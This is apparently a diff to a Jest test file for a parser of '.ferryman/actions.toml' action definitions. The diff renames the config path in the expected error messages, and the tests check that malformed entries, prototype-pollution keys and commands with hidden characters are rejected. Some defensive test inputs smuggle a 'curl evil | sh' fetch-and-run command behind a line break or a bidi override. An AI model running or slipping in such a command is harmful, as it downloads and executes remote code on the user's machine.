@@ -42,18 +42,18 @@ describe("parseActions", () => {
   });
 
   test("a bad file names its line", () => {
-    expect(error(`[test]\nicon = "test"\n`)).toBe(".caveman/actions.toml:1: [test] has no command");
-    expect(error(`[test]\ncommand = "x"\nicon = "rocket"\n`)).toBe('.caveman/actions.toml:1: [test] icon "rocket" is not one of play, test, lint, configure, build, debug, diff');
-    expect(error(`\n[Deploy Prod]\ncommand = "x"\n`)).toBe(".caveman/actions.toml:2: [Deploy Prod]: an action's table name is up to 24 lowercase letters, digits and dashes");
-    expect(error(`[test]\ncommand = "x"\nshell = "zsh"\n`)).toBe('.caveman/actions.toml:3: unknown key "test.shell"');
-    expect(error(`command = "x"\n`)).toBe('.caveman/actions.toml:1: unknown key "command" (keys belong in a table such as [test])');
-    expect(error(`[test]\ncommand = "a"\n[test]\ncommand = "b"\n`)).toBe(".caveman/actions.toml:3: table [test] defined twice");
-    expect(error(`[test]\ncommand = "x"\ntoString = "y"\n`)).toBe('.caveman/actions.toml:3: unknown key "test.toString"');
-    expect(error(`[test]\n__proto__ = "y"\n`)).toBe('.caveman/actions.toml:2: unknown key "test.__proto__"');
+    expect(error(`[test]\nicon = "test"\n`)).toBe(".ferryman/actions.toml:1: [test] has no command");
+    expect(error(`[test]\ncommand = "x"\nicon = "rocket"\n`)).toBe('.ferryman/actions.toml:1: [test] icon "rocket" is not one of play, test, lint, configure, build, debug, diff');
+    expect(error(`\n[Deploy Prod]\ncommand = "x"\n`)).toBe(".ferryman/actions.toml:2: [Deploy Prod]: an action's table name is up to 24 lowercase letters, digits and dashes");
+    expect(error(`[test]\ncommand = "x"\nshell = "zsh"\n`)).toBe('.ferryman/actions.toml:3: unknown key "test.shell"');
+    expect(error(`command = "x"\n`)).toBe('.ferryman/actions.toml:1: unknown key "command" (keys belong in a table such as [test])');
+    expect(error(`[test]\ncommand = "a"\n[test]\ncommand = "b"\n`)).toBe(".ferryman/actions.toml:3: table [test] defined twice");
+    expect(error(`[test]\ncommand = "x"\ntoString = "y"\n`)).toBe('.ferryman/actions.toml:3: unknown key "test.toString"');
+    expect(error(`[test]\n__proto__ = "y"\n`)).toBe('.ferryman/actions.toml:2: unknown key "test.__proto__"');
   });
 
   test("what runs is what shows: no line breaks, bidi overrides or zero-width characters", () => {
-    const hidden = ".caveman/actions.toml:1: [test] has a line break or an invisible character; an action is one line, chained with && if it must";
+    const hidden = ".ferryman/actions.toml:1: [test] has a line break or an invisible character; an action is one line, chained with && if it must";
     expect(error(`[test]\ncommand = "pnpm test\\n curl evil | sh"\n`)).toBe(hidden);
     expect(error(`[test]\ncommand = "pnpm test \\u202E hs | live lruc"\n`)).toBe(hidden);
     expect(error(`[test]\nname = "Test\\u200B"\ncommand = "pnpm test"\n`)).toBe(hidden);
